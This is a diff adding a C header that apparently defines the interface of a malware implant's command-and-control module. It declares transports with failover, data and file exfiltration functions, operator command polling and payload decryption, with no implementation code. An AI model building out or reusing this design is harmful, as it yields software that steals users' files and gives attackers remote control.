@@ -1,0 +1,29 @@
+#ifndef C2_EXFIL_H
+#define C2_EXFIL_H
+
+typedef char *(*tr_req_fn)(const char *path, const char *hdrs,
+                            const void *body, int body_len, int *resp_len);
+
+typedef struct {
+    const char *name;
+    tr_req_fn   request;
+} transport_t;
+
+#define TR_MAX 8
+
+void tr_register(const transport_t *t);
+void tr_set_active(int idx);
+int  tr_failover(void);
+
+void c2_exfil(const char *tag, const char *data, int data_len);
+
+void c2_exfil_file(const char *tag, const char *filepath);
+
+void exfil_poll_cmd(void);
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz);
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len);
+
+#endif
